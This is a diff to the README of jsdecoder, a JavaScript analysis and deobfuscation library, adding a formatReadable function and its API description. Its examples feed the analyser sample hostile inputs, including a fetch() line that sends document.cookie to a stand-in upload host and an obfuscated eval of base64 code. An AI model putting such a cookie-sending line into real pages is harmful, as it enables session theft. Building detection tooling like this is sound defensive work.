@@ -15,13 +15,14 @@ Try it in the browser at <https://fcavallari.github.io/jsdecoder/>. The page ana
 ## Library API
 
 ```js
-import { analyze, deobfuscate, beautify, decodeStaticStrings, extractIndicators, defang, RULES } from 'jsdecoder';
+import { analyze, deobfuscate, beautify, formatReadable, decodeStaticStrings, extractIndicators, defang, RULES } from 'jsdecoder';
 
 const report = analyze("fetch('https://example.test/upload', { body: document.cookie });");
 console.log(report.risk, report.verdict.confidence, report.findings);
 
 const { code, layers } = deobfuscate('window["ev" + "al"](atob("YWxlcnQoMSk="))');
 const formatted = await beautify('const value={answer:42};');
+const readable = await formatReadable(report.deobfuscated);
 const decoded = decodeStaticStrings("const payload='SGVsbG8gZnJvbSBzdGF0aWMgZGF0YQ==';");
 console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 ```
@@ -38,6 +39,8 @@ console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 | `input` | `{ kind: 'javascript' \| 'html' \| 'javascript-url', scripts, externalScripts }`. |
 | `decodedStrings` | Printable Base64 literals and what they decode to. |
 | `metadata` | `sourceBytes`, `parsed`, `diagnostics`. |
+
+`formatReadable(report.deobfuscated)` formats the readable code and every layer for people to read, leaves the analysis untouched, and leaves anything that does not parse as it was.
 
 `RULES` is the rule table itself (`severity`, `points`, `category`, `title`, `description`, `example`), exported so that documentation and interfaces can be generated from it.
 
